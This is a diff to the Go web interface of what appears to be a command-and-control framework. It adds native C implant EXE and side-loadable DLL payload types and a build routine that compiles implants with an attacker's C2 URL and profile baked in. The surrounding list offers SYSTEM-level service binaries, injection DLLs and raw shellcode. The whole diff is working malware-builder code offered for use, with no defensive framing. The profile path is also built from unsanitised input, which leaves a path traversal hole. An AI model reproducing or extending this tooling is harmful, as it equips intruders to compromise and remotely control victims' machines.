@@ -26,6 +26,7 @@ type PayloadRequest struct {
 	Obfuscate      bool   `json:"obfuscate"`       // Use garble (legacy boolean)
 	ObfuscateLevel string `json:"obfuscate_level"` // "none" | "strip" | "garble"
 	AppTemplate    string `json:"app_template"`    // For "app" type — template name
+	Profile        string `json:"profile"`         // For C implant types — C2 profile name
 }
 
 // PayloadResponse is returned after generation.
@@ -60,6 +61,8 @@ func (w *WebUI) handlePayloadTypes(rw http.ResponseWriter, r *http.Request) {
 		{"id": "svc-exe", "name": "Windows Service EXE", "icon": "⚙️", "category": "Service", "desc": "Windows service binary — install with sc create, runs as SYSTEM"},
 		{"id": "dll", "name": "DLL Payload", "icon": "📦", "category": "DLL", "desc": "DLL payload for sideloading or injection"},
 		{"id": "shellcode-raw", "name": "Raw Shellcode", "icon": "💾", "category": "Shellcode", "desc": "Position-independent shellcode (.bin)"},
+		{"id": "c-exe", "name": "PhantomImplant (C) EXE", "icon": "🪟", "category": "C Implant", "desc": "Native C implant EXE (profile-aware build)"},
+		{"id": "c-dll", "name": "PhantomImplant (C) DLL", "icon": "📦", "category": "C Implant", "desc": "Native C implant DLL (DllMain, side-loadable)"},
 	}
 
 	rw.Header().Set("Content-Type", "application/json")
@@ -184,8 +187,110 @@ func (w *WebUI) handlePayloadGenerate(rw http.ResponseWriter, r *http.Request) {
 			})
 		}
 
+	case "c-exe", "c-dll":
+		json.NewEncoder(rw).Encode(w.buildCImplant(req))
+
 	default:
 		json.NewEncoder(rw).Encode(PayloadResponse{Success: false, Message: "Unknown payload type: " + req.Type})
+	}
+}
+
+// buildCImplant builds the native C implant (PhantomImplant) with the selected
+// C2 URL and HTTP profile baked in.
+func (w *WebUI) buildCImplant(req PayloadRequest) PayloadResponse {
+	implantDir := os.Getenv("PHANTOM_IMPLANT_DIR")
+	if implantDir == "" {
+		root, _ := os.Getwd()
+		for i := 0; i < 4; i++ {
+			cand := filepath.Join(root, "phantom-implant")
+			if info, err := os.Stat(cand); err == nil && info.IsDir() {
+				implantDir = cand
+				break
+			}
+			parent := filepath.Dir(root)
+			if parent == root {
+				break
+			}
+			root = parent
+		}
+		if implantDir == "" {
+			if home, err := os.UserHomeDir(); err == nil {
+				cand := filepath.Join(home, "phantom-implant")
+				if info, err := os.Stat(cand); err == nil && info.IsDir() {
+					implantDir = cand
+				}
+			}
+		}
+	}
+	if implantDir == "" {
+		return PayloadResponse{Success: false, Message: "PhantomImplant source dir not found (set PHANTOM_IMPLANT_DIR)"}
+	}
+
+	profile := strings.TrimSpace(req.Profile)
+	if profile == "" {
+		profile = "default"
+	}
+	safeProfile := ""
+	for _, r := range profile {
+		if (r >= 'a' && r <= 'z') || (r >= 'A' && r <= 'Z') || (r >= '0' && r <= '9') || r == '-' || r == '_' {
+			safeProfile += string(r)
+		}
+	}
+	if safeProfile == "" {
+		safeProfile = "default"
+	}
+
+	profileYAML := filepath.Join(findRoot(), "configs", "profiles", profile+".yaml")
+
+	makeArgs := []string{"release", "PROFILE_YAML=" + profileYAML}
+	ext := ".exe"
+	baseName := "phantom-implant"
+	if req.Type == "c-dll" {
+		makeArgs = []string{"dll", "DLL_NAME=phantom", "PROFILE_YAML=" + profileYAML}
+		ext = ".dll"
+		baseName = "phantom"
+	}
+	if strings.TrimSpace(req.ListenerURL) != "" {
+		makeArgs = append(makeArgs, "C2_URL="+strings.TrimSpace(req.ListenerURL))
+	}
+
+	cmd := exec.Command("make", makeArgs...)
+	cmd.Dir = implantDir
+	out, err := cmd.CombinedOutput()
+	if err != nil {
+		msg := strings.TrimSpace(string(out))
+		if len(msg) > 600 {
+			msg = msg[len(msg)-600:]
+		}
+		return PayloadResponse{Success: false, Message: fmt.Sprintf("C implant build failed: %v\n%s", err, msg)}
+	}
+
+	srcPath := filepath.Join(implantDir, "build", baseName+ext)
+	data, err := os.ReadFile(srcPath)
+	if err != nil {
+		return PayloadResponse{Success: false, Message: fmt.Sprintf("build output missing: %v", err)}
+	}
+	if err := os.MkdirAll(filepath.Join("build", "agents"), 0755); err != nil {
+		return PayloadResponse{Success: false, Message: err.Error()}
+	}
+	filename := fmt.Sprintf("phantom-implant_c_%s_%s%s", safeProfile, req.Type, ext)
+	destPath := filepath.Join("build", "agents", filename)
+	if err := os.WriteFile(destPath, data, 0755); err != nil {
+		return PayloadResponse{Success: false, Message: err.Error()}
+	}
+
+	size := fmt.Sprintf("%.1f KB", float64(len(data))/1024)
+	if len(data) >= 1024*1024 {
+		size = fmt.Sprintf("%.1f MB", float64(len(data))/1024/1024)
+	}
+	AddPayloadRecord(req.Type, filename, destPath, size, req.ListenerURL)
+	return PayloadResponse{
+		Success:  true,
+		Message:  fmt.Sprintf("C implant built (%s, profile %s, %s)", req.Type, profile, size),
+		Filename: filename,
+		FilePath: destPath,
+		Size:     size,
+		Type:     req.Type,
 	}
 }
 
